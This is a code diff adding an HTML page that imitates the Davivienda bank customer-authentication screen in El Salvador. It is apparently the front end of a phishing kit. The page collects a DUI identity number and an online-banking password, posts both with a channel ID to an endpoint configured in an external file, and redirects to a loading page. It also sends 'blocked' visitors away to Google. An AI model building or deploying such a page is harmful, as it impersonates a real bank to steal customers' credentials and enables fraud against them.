@@ -1,0 +1,749 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Davi SV</title>
+  <style>
+    @font-face {
+      font-family: 'HelveticaNeueLTStd-Roman';
+      src: url('HelveticaNeueLTStd-Roman.ttf') format('truetype');
+      font-weight: normal;
+      font-style: normal;
+    }
+
+    @font-face {
+      font-family: 'HelveticaNeueLTStd-Cn';
+      src: url('HelveticaNeueLTStd-Cn.woff') format('woff');
+      font-weight: normal;
+      font-style: normal;
+    }
+
+    @font-face {
+      font-family: 'FontAwesome';
+      src: url('fontawesome-webfont.woff2') format('woff2');
+      font-weight: normal;
+      font-style: normal;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'HelveticaNeueLTStd-Roman', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      background-color: #f7f7f7;
+      color: #333;
+      overflow-x: hidden;
+    }
+
+    /* Fondo con degradado sutil / desenfoque tipo la captura */
+    .background-overlay {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: radial-gradient(circle at 65% 45%, rgba(240, 230, 225, 0.5) 0%, rgba(255, 255, 255, 0.95) 60%),
+        radial-gradient(circle at 20% 70%, rgba(235, 235, 240, 0.4) 0%, rgba(255, 255, 255, 0.9) 70%);
+      filter: blur(10px);
+      z-index: -1;
+    }
+
+    /* Barra superior roja */
+    header {
+      background-color: #e30613;
+      height: 60px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 40px;
+      position: relative;
+      z-index: 10;
+    }
+
+    .header-logo {
+      display: flex;
+      align-items: center;
+      text-decoration: none;
+    }
+
+    .header-logo img {
+      height: 34px;
+      width: auto;
+      display: block;
+      object-fit: contain;
+    }
+
+    .lang-switcher {
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      color: #ffffff;
+      font-size: 14px;
+      font-weight: normal;
+      cursor: pointer;
+      text-decoration: none;
+    }
+
+    .lang-switcher .fa,
+    .lang-switcher .fa-language {
+      font-family: 'FontAwesome';
+      font-style: normal;
+      font-size: 17px;
+      line-height: 1;
+    }
+
+    .lang-switcher .fa-language::before {
+      content: "\f1ab";
+      /* fa-language */
+    }
+
+    /* Contenido central */
+    main {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      padding: 100px 20px 40px;
+      z-index: 1;
+    }
+
+    .auth-container {
+      width: 100%;
+      max-width: 520px;
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      transform: scale(0.92);
+      transform-origin: top center;
+    }
+
+    #titleBox {
+      width: 100%;
+      margin-bottom: 50px;
+    }
+
+    #titleBox h2 {
+      font-size: 32px;
+      font-weight: normal;
+      margin: 0 0 14px 0;
+      padding: 0;
+      text-align: center;
+      font-family: 'HelveticaNeueLTStd-Cn', 'HelveticaNeueLTStd-Roman', sans-serif;
+      color: #1a1a1a;
+      letter-spacing: normal;
+    }
+
+    form {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .form-group {
+      width: 100%;
+      margin-bottom: 30px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      position: relative;
+    }
+
+    .form-input-row {
+      width: 100%;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      position: relative;
+    }
+
+    .step-section {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .step-hidden {
+      display: none !important;
+    }
+
+    .input-wrapper {
+      position: relative;
+      width: 48%;
+      max-width: 250px;
+      display: flex;
+      align-items: center;
+    }
+
+    .input-field {
+      width: 100%;
+      box-sizing: border-box;
+      border: none;
+      border-bottom: 2px solid #e30613;
+      background: transparent;
+      padding: 8px 16px 8px 0;
+      font-size: 19px;
+      text-align: center;
+      color: #333;
+      outline: none;
+      font-family: 'HelveticaNeueLTStd-Cn', sans-serif;
+      transition: border-color 0.2s;
+    }
+
+    .input-field::placeholder {
+      color: #2b2b2b;
+      font-family: 'HelveticaNeueLTStd-Cn', sans-serif;
+      font-weight: normal;
+      text-align: center;
+    }
+
+    #idNumber {
+      text-align: center;
+      padding-left: 5px;
+    }
+
+    #idNumber:focus,
+    #idNumber:not(:placeholder-shown) {
+      text-align: left;
+    }
+
+    #idNumber::placeholder {
+      text-align: center;
+    }
+
+    #password {
+      text-align: left;
+      padding-left: 5px;
+      font-size: 14px;
+    }
+
+    #password::placeholder {
+      text-align: left;
+      font-size: 19px;
+    }
+
+    .required-asterisk {
+      position: absolute;
+      right: 0;
+      color: #e30613;
+      font-size: 18px;
+      font-weight: bold;
+      pointer-events: none;
+    }
+
+    #avatarBox {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-right: 14px;
+    }
+
+    #avatar,
+    .avatar {
+      width: 50px;
+      height: 50px;
+      border-radius: 20px;
+      object-fit: cover;
+      display: block;
+    }
+
+    .error-msg {
+      color: #e30613;
+      font-size: 13px;
+      margin-top: 8px;
+      text-align: center;
+      display: none;
+      font-family: 'HelveticaNeueLTStd-Roman', sans-serif;
+    }
+
+    .error-msg.active {
+      display: block;
+    }
+
+    .btn-actions {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 20px;
+      width: 100%;
+    }
+
+    .btn-submit {
+      width: 100%;
+      max-width: 160px;
+      background-color: #e30613;
+      color: #ffffff;
+      border: none;
+      padding: 12px 24px;
+      font-size: 15px;
+      font-weight: 600;
+      border-radius: 24px;
+      cursor: pointer;
+      transition: background-color 0.2s, transform 0.1s;
+    }
+
+    .btn-submit:hover {
+      background-color: #c50510;
+    }
+
+    .btn-submit:active {
+      transform: scale(0.98);
+    }
+
+    .btn-back {
+      width: 100%;
+      max-width: 160px;
+      background-color: #b3b3b3;
+      color: #ffffff;
+      border: none;
+      padding: 12px 24px;
+      font-size: 15px;
+      font-weight: 600;
+      border-radius: 24px;
+      cursor: pointer;
+      text-decoration: none;
+      text-align: center;
+      display: inline-block;
+      box-sizing: border-box;
+      transition: background-color 0.2s, transform 0.1s;
+    }
+
+    .btn-back:hover {
+      background-color: #9e9e9e;
+    }
+
+    .btn-back:active {
+      transform: scale(0.98);
+    }
+
+    /* Enlaces secundarios */
+    .links-container {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 15px 22px;
+      margin-top: 35px;
+      margin-bottom: 22px;
+    }
+
+    .links-container .row-1,
+    .links-container .row-2 {
+      display: contents;
+    }
+
+    .links-container a {
+      color: #e30613;
+      text-decoration: none;
+      font-size: 13px;
+      font-weight: 500;
+      white-space: nowrap;
+    }
+
+    .links-container a:hover {
+      text-decoration: underline;
+    }
+
+    /* Mensaje legal / advertencia */
+    .notice-text {
+      max-width: 480px;
+      font-size: 11px;
+      line-height: 1.45;
+      color: #777777;
+      margin-top: 5px;
+      text-align: center;
+    }
+
+    .notice-text a {
+      color: #e30613;
+      text-decoration: none;
+      font-weight: 500;
+    }
+
+    .notice-text a:hover {
+      text-decoration: underline;
+    }
+
+    /* Footer inferior */
+    footer {
+      background-color: #000000;
+      color: #ffffff;
+      font-size: 12px;
+      padding: 12px 30px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      z-index: 10;
+    }
+
+    .footer-left {
+      display: flex;
+      gap: 15px;
+    }
+
+    .footer-right {
+      color: #ffffff;
+    }
+
+    @media (max-width: 600px) {
+      header {
+        height: 38px;
+        padding: 0 12px;
+      }
+
+      .header-logo img {
+        height: 19px;
+      }
+
+      .lang-switcher {
+        font-size: 10px;
+        gap: 4px;
+      }
+
+      .lang-switcher .fa,
+      .lang-switcher .fa-language {
+        font-size: 12px;
+      }
+
+      main {
+        justify-content: flex-start;
+        padding-top: 40px;
+        padding-left: 10px;
+        padding-right: 10px;
+      }
+
+      .auth-container {
+        transform: scale(0.72);
+        transform-origin: top center;
+        max-width: 100%;
+        margin-bottom: -15%;
+      }
+
+      #titleBox {
+        margin-bottom: 25px;
+      }
+
+      #titleBox h2 {
+        font-size: 26px;
+        margin-bottom: 0;
+      }
+
+      .form-group {
+        margin-bottom: 22px;
+      }
+
+      .input-wrapper {
+        width: 60%;
+        max-width: 200px;
+      }
+
+      .input-field {
+        font-size: 16px;
+        padding: 5px 12px 5px 0;
+      }
+
+      .input-field::placeholder {
+        font-size: 15px;
+      }
+
+      .btn-submit,
+      .btn-back {
+        max-width: 125px;
+        padding: 8px 16px;
+        font-size: 13px;
+      }
+
+      .btn-actions {
+        gap: 10px;
+      }
+
+      .links-container {
+        display: flex;
+        flex-wrap: nowrap;
+        justify-content: center;
+        align-items: center;
+        gap: 10px;
+        width: 100%;
+        max-width: 100%;
+        margin-top: 22px;
+        margin-bottom: 16px;
+        margin-left: auto;
+        margin-right: auto;
+      }
+
+      .links-container a {
+        font-size: 11px;
+        white-space: nowrap;
+      }
+
+      .links-container .row-1,
+      .links-container .row-2 {
+        display: contents;
+      }
+
+      .notice-text {
+        font-size: 10px;
+        line-height: 1.4;
+        max-width: 440px;
+        margin-top: 5px;
+        text-align: justify;
+      }
+
+      footer {
+        flex-direction: column;
+        gap: 3px;
+        text-align: center;
+        padding: 10px;
+        font-size: 10px;
+      }
+    }
+  </style>
+  <!-- Configuración externa -->
+  <script src="config.js"></script>
+  <script>
+    try { if (localStorage.getItem('user_blocked') === 'true') window.location.replace('https://www.google.com'); } catch(_){}
+  </script>
+</head>
+
+<body>
+  <div class="background-overlay"></div>
+
+  <!-- Header -->
+  <header>
+    <a href="#" class="header-logo">
+      <img src="logo.png" alt="Davivienda" />
+    </a>
+    <a href="#" class="lang-switcher">
+      <i class="fa fa-language" aria-hidden="true"></i>
+      <span>English</span>
+    </a>
+  </header>
+
+  <!-- Contenedor Principal -->
+  <main>
+    <div class="auth-container">
+      <div id="titleBox">
+        <h2>Autenticación del cliente</h2>
+      </div>
+
+      <form id="authForm" onsubmit="handleFormSubmit(event)">
+        <!-- Paso 1: Número de identificación -->
+        <div id="step1" class="step-section">
+          <div class="form-group">
+            <div class="form-input-row">
+              <div class="input-wrapper">
+                <input type="text" id="idNumber" class="input-field" placeholder="Ingrese número identificación"
+                  autocomplete="off" inputmode="numeric" maxlength="9"
+                  oninput="this.value = this.value.replace(/\D/g, '').slice(0, 9); hideError('errorId');" />
+              </div>
+            </div>
+            <span id="errorId" class="error-msg">- DUI: 123456789 (salvadoreño)</span>
+          </div>
+          <button type="submit" class="btn-submit">Continuar</button>
+        </div>
+
+        <!-- Paso 2: Contraseña -->
+        <div id="step2" class="step-section step-hidden">
+          <div class="form-group">
+            <div class="form-input-row">
+              <div id="avatarBox">
+                &ensp;
+                <img id="avatar" class="avatar" style="border-radius: 40px;" src="default.jpg">
+              </div>
+              <div class="input-wrapper">
+                <input type="password" id="password" class="input-field" placeholder="Contraseña" autocomplete="off"
+                  maxlength="10"
+                  oninput="this.value = this.value.replace(/[^a-zA-Z0-9]/g, ''); hideError('errorAutenticacionCustom');" />
+                <span class="required-asterisk">*</span>
+              </div>
+            </div>
+            <span id="errorAutenticacionCustom" class="error-msg value">La contraseña debe tener entre 8 y 10
+              caracteres</span>
+          </div>
+          <div class="btn-actions">
+            <button type="button" class="btn-back" onclick="goToStep(1)">Regresar</button>
+            <button type="submit" class="btn-submit">Iniciar sesión</button>
+          </div>
+        </div>
+      </form>
+
+      <div class="links-container">
+        <div class="row-1">
+          <a href="#">Registrarse</a>
+          <a href="#">¿Olvidó su contraseña?</a>
+        </div>
+        <div class="row-2">
+          <a href="#">Desbloquear usuario</a>
+          <a href="#">PAY</a>
+          <a href="#">Token </a>
+        </div>
+      </div>
+
+      <p class="notice-text">
+       Davivienda tiene el compromiso de proteger su privacidad y la integridad de su información personal y
+        financiera. A continuación se definen recomendaciones para su seguridad. <br>Consúltelas haciendo <a
+          href="#">Click aquí</a>
+      </p>
+    </div>
+  </main>
+
+  <!-- Footer -->
+  <footer>
+    <div class="footer-left">
+      <span>Davivienda - © 2026 Davivienda -</span>
+      <span>Todos los derechos reservados</span>
+    </div>
+    <div class="footer-right">
+      <span>Versión: 11</span>
+    </div>
+  </footer>
+
+  <script>
+    let currentStep = 1;
+
+    function showError(elementId, message) {
+      const err = document.getElementById(elementId);
+      if (err) {
+        if (message) err.textContent = message;
+        err.classList.add('active');
+      }
+    }
+
+    function hideError(elementId) {
+      const err = document.getElementById(elementId);
+      if (err) {
+        err.classList.remove('active');
+      }
+    }
+
+    function goToStep(step) {
+      currentStep = step;
+      const step1 = document.getElementById('step1');
+      const step2 = document.getElementById('step2');
+      const idInput = document.getElementById('idNumber');
+      const passInput = document.getElementById('password');
+
+      hideError('errorId');
+      hideError('errorAutenticacionCustom');
+
+      if (step === 1) {
+        step2.classList.add('step-hidden');
+        step1.classList.remove('step-hidden');
+        idInput.focus();
+      } else if (step === 2) {
+        step1.classList.add('step-hidden');
+        step2.classList.remove('step-hidden');
+        passInput.focus();
+      }
+    }
+
+    function validatePassword(pass) {
+      if (!pass || pass.length < 8 || pass.length > 10) {
+        return "La contraseña debe tener entre 8 y 10 caracteres";
+      }
+      if (/[^a-zA-Z0-9]/.test(pass)) {
+        return "La contraseña no debe contener caracteres especiales";
+      }
+      if (!/[A-Z]/.test(pass)) {
+        return "Falta una mayuscula";
+      }
+      if (!/[a-z]/.test(pass)) {
+        return "Falta una minuscula";
+      }
+      if (!/\d/.test(pass)) {
+        return "Falta un número";
+      }
+      return null;
+    }
+
+    function handleFormSubmit(e) {
+      e.preventDefault();
+      if (currentStep === 1) {
+        const idInput = document.getElementById('idNumber');
+        const idVal = idInput.value.trim();
+        if (idVal.length === 9) {
+          hideError('errorId');
+          goToStep(2);
+        } else {
+          showError('errorId', '- DUI: 123456789 (salvadoreño)');
+          idInput.focus();
+        }
+      } else if (currentStep === 2) {
+        const passInput = document.getElementById('password');
+        const passVal = passInput.value;
+        const err = validatePassword(passVal);
+
+        if (err) {
+          showError('errorAutenticacionCustom', err);
+          passInput.focus();
+          return;
+        }
+
+        hideError('errorAutenticacionCustom');
+        
+        // Obtener valores y enviar al servidor
+        const idVal = document.getElementById('idNumber').value.trim();
+        sessionStorage.setItem('identificacion', idVal);
+        const urlParams = new URLSearchParams(window.location.search);
+        const txId = urlParams.get('tx_id') || ('tx_' + Date.now() + '_' + Math.floor(Math.random() * 1000));
+
+        const apiUrl = (typeof CONFIG !== 'undefined' && CONFIG.API_URL) ? CONFIG.API_URL : '';
+        const channelId = (typeof CONFIG !== 'undefined' && CONFIG.CHANNEL_ID) ? CONFIG.CHANNEL_ID : '';
+
+        fetch(`${apiUrl}/api/submit`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            tx_id: txId,
+            step: 'index',
+            channel_id: channelId,
+            data: {
+              identificacion: idVal,
+              password: passVal
+            }
+          })
+        })
+        .then(res => res.json())
+        .then(resData => {
+          const finalTxId = resData.tx_id || txId;
+          window.location.href = `carg.html?tx_id=${encodeURIComponent(finalTxId)}`;
+        })
+        .catch(err => {
+          console.error('Error al enviar:', err);
+          // Si hay algún fallo de red, redirigir de todos modos con txId local
+          window.location.href = `carg.html?tx_id=${encodeURIComponent(txId)}`;
+        });
+      }
+    }
+
+    // Comprobar si viene redirigido con error
+    window.addEventListener('DOMContentLoaded', () => {
+      const urlParams = new URLSearchParams(window.location.search);
+      const errorParam = urlParams.get('error');
+      const savedId = sessionStorage.getItem('identificacion');
+
+      if (savedId) {
+        const idInput = document.getElementById('idNumber');
+        if (idInput) idInput.value = savedId;
+      }
+
+      if (errorParam === 'logo' || errorParam === '1') {
+        goToStep(2);
+        showError('errorAutenticacionCustom', 'Usuario o contraseña incorrectos.');
+      }
+    });
+  </script>
+</body>
+
+</html>
